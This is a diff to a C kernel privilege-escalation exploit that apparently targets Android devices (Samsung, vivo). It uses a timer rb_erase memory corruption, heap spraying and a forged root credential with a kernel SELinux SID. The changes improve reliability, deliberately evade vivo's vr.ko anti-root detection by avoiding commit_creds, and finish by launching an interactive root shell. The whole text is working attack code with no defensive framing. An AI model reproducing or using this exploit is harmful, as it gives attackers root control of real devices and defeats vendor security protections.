@@ -697,6 +697,21 @@ static int g_probe;
 static int g_selinux_target; /* single write goes to selinux_state */
 static unsigned long long g_child_task;
 static unsigned long long g_write_value;
+/*
+ * The fake cred lives inside the reclaimed page that the spray
+ * filled.  The next plant sprays the same page again, and a fresh
+ * payload is zero filled, so the cred bytes have to be copied back
+ * in at the offset that matches their address.  g_fake_cred_addr is
+ * the address the cred occupies, g_fake_blob_addr the address of the
+ * SELinux blob it points at.
+ */
+static unsigned char g_fake_cred_copy[0x100];
+static size_t g_fake_cred_copy_len;
+static unsigned char g_fake_blob_copy[0x80];
+static size_t g_fake_blob_copy_len;
+static unsigned long long g_fake_cred_addr;
+static unsigned long long g_fake_blob_addr;
+static int g_fake_cred_valid;
 /* pty plumbing: the parent keeps the master, the child gets the slave as
  * fd 9 and the parent relays master <-> terminal.  The child's stdout no
  * longer has to be inherited correctly for its output to be seen. */
@@ -2576,6 +2591,38 @@ static void park_forever(const char *why)
  *   fake: parent=node -> rb_erase writes node to target (task->cred); the
  *         fake cred fields are overlaid at the same offset by run_plant.
  */
+/*
+ * Copy saved bytes back into a spray payload so that a second plant
+ * that reuses the same page does not wipe them.  src_addr is the
+ * absolute address the bytes belong to, base the address the payload
+ * starts at.  Only the overlap between the payload and the blob is
+ * rewritten; bytes outside the payload were never touched.
+ */
+static void copy_back(unsigned char *payload, unsigned long long base,
+                      unsigned long long src_addr,
+                      const unsigned char *src, size_t len)
+{
+    size_t off, skip, n;
+
+    if (src_addr >= base)
+    {
+        off = (size_t)(src_addr - base);
+        skip = 0;
+    }
+    else
+    {
+        off = 0;
+        skip = (size_t)(base - src_addr);
+    }
+    if (off >= SOCKBUF || skip >= len)
+        return;
+    n = len - skip;
+    if (off + n > SOCKBUF)
+        n = SOCKBUF - off;
+    if (n)
+        memcpy(payload + off, src + skip, n);
+}
+
 static void build_payload(unsigned char *buf, size_t off,
                           unsigned long long parent, unsigned long long target)
 {
@@ -3512,11 +3559,29 @@ static void run_plant(unsigned long long target, int tag, int mode,
              * euid and the caps are never touched by the erase.
              */
             build_payload(payload, off, V + TIMER_NODE_OFF + FAKE_CRED_OFF, target);
-            c[0] = 0x0000000000000001ULL; /* usage=1 */
-            c[1] = 0; /* uid/gid (6.6) or gid/suid (6.1) */
-            c[2] = 0; /* suid/sgid or sgid/euid */
-            c[3] = 0; /* euid/egid */
-            c[4] = 0; /* fsuid/fsgid, plus securebits on 6.1 */
+            /*
+             * usage = 3: the cred must never reach zero, or the
+             * exec's put_cred() frees it and kfree()s a pointer that
+             * lives inside a sprayed page.  usage = 3 also keeps the low
+             * bits of the word at fake+0 clear.
+             *
+             * c[1] holds the node address.  rb_erase() publishes
+             * parent_color through *rb_left and then keeps the node in the
+             * tree by pointing the parent slot at rb_left, which
+             * overwrites the gid/suid word with the write target.  With
+             * that word equal to the node address, rb_next() walks up to
+             * the fake cred, sees an empty parent and returns NULL, so
+             * posix_cpu_timers_exit() stops right after this erase and
+             * never walks into the cred a second time (that second walk
+             * would relink the cred and corrupt its uid word).  The exit
+             * loop also zeroes node+0x20, which is exactly fake+8, so the
+             * polluted gid and suid are cleared right after the erase.
+             */
+            c[0] = 0x0000000000000003ULL; /* usage=3, uid=0 */
+            c[1] = V + TIMER_NODE_OFF;     /* gid|suid = node addr */
+            c[2] = 0; /* sgid|euid */
+            c[3] = 0; /* egid|fsuid */
+            c[4] = 0; /* fsgid|securebits */
             {
                 size_t ci = FAKE_CAPS_OFF / 8;
 
@@ -3538,11 +3603,40 @@ static void run_plant(unsigned long long target, int tag, int mode,
             for (int i = 0; i < 8; i++)
                 *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF +
                                   i * 4) = SELINUX_SID_KERNEL;
+            /*
+             * Keep a copy: the real_cred plant sprays the same page again
+             * and a zero filled payload would wipe the fake cred that
+             * task->cred already points at.
+             */
+            memcpy(g_fake_cred_copy, payload + cb, CRED_SIZE);
+            g_fake_cred_copy_len = CRED_SIZE;
+            memcpy(g_fake_blob_copy, payload + blob, 0x40);
+            g_fake_blob_copy_len = 0x40;
+            g_fake_cred_addr = page + cb;
+            g_fake_blob_addr = page + blob;
+            g_fake_cred_valid = 1;
             logf("[+] plant%d fake cred node=%#zx cb=%#zx blob=%#zx "
                  "sec=%#llx\n", tag, off, cb, blob, page + blob);
         }
         else
         {
+            /*
+             * The real_cred plant sprays the same page again.  If the page
+             * that holds the fake cred comes back from the page allocator,
+             * the zero filled payload would wipe it and the child would
+             * come up with a NULL user_ns.  Copy the saved bytes back in
+             * at the offset that matches their address, before the node
+             * fields are written.
+             */
+            if (g_fake_cred_valid)
+            {
+                unsigned long long a2 = V & SLAB_MASK;
+
+                copy_back(payload, a2, g_fake_cred_addr,
+                          g_fake_cred_copy, g_fake_cred_copy_len);
+                copy_back(payload, a2, g_fake_blob_addr,
+                          g_fake_blob_copy, g_fake_blob_copy_len);
+            }
             build_payload(payload, off, g_write_value, target);
         }
         slab_usage("pre-exec");
@@ -4167,19 +4261,34 @@ static int wait_child_main(const char *mode, int samsung)
         w = fork();
         if (w == 0)
         {
-            char *const av[] = {(char *)"sh",
-                                (char *)"/data/local/tmp/ksu_stage.sh", NULL};
+            char *const av[] = {(char *)"sh", (char *)"-i", NULL};
             long sg, su;
             uid_t ru = 0, eu = 0, suid = 0;
             int se;
 
-            errno = 0;
-            sg = syscall(SYS_setresgid, 0, 0, 0);
-            se = errno;
-            logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
-            errno = 0;
-            su = syscall(SYS_setuid, 0);
-            se = errno;
+            if (rep.uid == 0 && rep.euid == 0)
+            {
+                /*
+                 * Already root.  setresgid()/setuid() would be no-ops on
+                 * the ids, but they still call commit_creds(), and that is
+                 * exactly what the vivo vr.ko anti-root hook watches.  Skip
+                 * them so the shell is never tagged.
+                 */
+                logf("[fake] worker already uid 0; skipping setresgid/setuid\n");
+                sg = 0;
+                su = 0;
+                se = 0;
+            }
+            else
+            {
+                errno = 0;
+                sg = syscall(SYS_setresgid, 0, 0, 0);
+                se = errno;
+                logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
+                errno = 0;
+                su = syscall(SYS_setuid, 0);
+                se = errno;
+            }
             getresuid(&ru, &eu, &suid);
             rep.setuid_ret = (int)su;
             rep.setuid_errno = se;
@@ -4745,12 +4854,12 @@ int main(int argc, char **argv)
          * benign as well.
          */
         /*
-         * Turn off vivo's anti-root first.  Without this the child can
-         * become uid 0 and still be killed by vr.ko from its sys_exit
-         * probe, which shows up here as a missing child report.
+         * No vr bypass write here: it would store the value 0 into a
+         * kernel global and the exit path would walk the resulting fake
+         * tree root.  The anti-root is handled on the child side instead -
+         * the child never calls setuid()/setresgid(), so commit_creds()
+         * never runs and vr.ko never tags the task.
          */
-        if (defeat_vr(raw))
-            logf("[!] vr bypass missed; continuing anyway\n");
 
         unsigned long long zoff[5];
         int zidx[5];
@@ -4870,17 +4979,15 @@ int main(int argc, char **argv)
              */
             if (!g_slide)
                 park_forever("no KASLR slide");
-            if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0, "selinux",
-                            raw, NULL))
-            {
-                logf("[!] selinux permissive write missed; continuing\n");
-            }
-            else
-            {
-                logf("[+] SELinux permissive set\n");
-            }
-            if (defeat_vr(raw))
-                logf("[!] vr bypass missed; continuing anyway\n");
+            /*
+             * No SELinux write and no vr bypass here: both would write the
+             * value 0 into a kernel global.  A zero value makes rb_erase
+             * treat the stale node as parentless, so it publishes our target
+             * as the timer tree root, and posix_cpu_timers_exit then walks
+             * that target as an rb_node and dereferences target+8.  Every
+             * write below carries a non-zero value instead, which keeps the
+             * tree root intact and the exit path untouched.
+             */
 
             /*
              * One swap up front.  /proc/<pid>/status reports real_cred, a
@@ -4911,10 +5018,12 @@ int main(int argc, char **argv)
             logf("[+] task->real_cred=%#llx now points at %#llx\n",
                  g_child_task + OFF_TASK_CRED - 8, fake_addr);
 
-            /* rb_erase dirties the fake cred's uid word; repair it. */
-            if (stage_write(fake_addr + CRED_UID_OFF, 0, "fake_uid", raw,
-                            NULL))
-                park_forever("fake uid fix failed");
+            /*
+             * No uid repair is needed: the erase only dirties the gid/suid
+             * word at fake+8, and the exit loop zeroes node+0x20, which is
+             * that same word.  The uid word at fake+4 keeps the zero the
+             * payload wrote there.
+             */
         }
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
